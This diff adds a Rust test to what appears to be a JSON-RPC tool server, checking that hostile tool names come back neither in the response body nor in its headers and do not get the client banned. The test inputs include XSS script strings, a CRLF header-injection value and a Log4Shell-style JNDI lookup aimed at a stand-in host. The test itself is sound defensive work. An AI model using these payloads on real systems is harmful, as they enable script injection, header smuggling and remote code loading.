@@ -355,3 +355,22 @@ async fn a_refusal_has_no_text_and_sessions_have_new_names() {
     }
     assert!(shapes.len() > 1, "{shapes:?}");
 }
+
+/// What the name of a tool says comes back neither in the answer nor in its headers, and is no trap.
+#[tokio::test]
+async fn hostile_names_of_tools_do_not_come_back() {
+    let (app, client) = (serve_app().await, client());
+    for number in 5..9 {
+        let node = node(number, DeploymentMode::Standalone, app, |_| ()).await;
+        let agent = Agent::new(&node, &client, 81).await;
+        for name in ["<script>alert(1)</script>", "https://evil.example/x", "javascript:alert(1)", "a\r\nX-Evil: 1", "${jndi:ldap://evil.example/a}", &"a".repeat(5_000)] {
+            let answer = agent.post(&json!({"jsonrpc": "2.0", "id": 7, "method": "tools/call", "params": {"name": name, "arguments": {}}})).await;
+            assert_eq!(answer.status, 200, "{name}");
+            let result: Value = serde_json::from_str(&answer.body).expect("json");
+            assert_eq!(result["result"]["isError"], true, "{name}: {}", answer.body);
+            assert!(!answer.body.contains("evil") && !answer.body.contains("script") && answer.body.len() < 300, "{name}: {}", answer.body);
+            assert!(!answer.headers.contains_key("x-evil"), "{name}");
+        }
+        assert!(node.bans.check(&ActorKey::Ip([198, 51, 100, 81].into()), None, now_ms()) == BanVerdict::Allow, "a wrong name is no trap");
+    }
+}
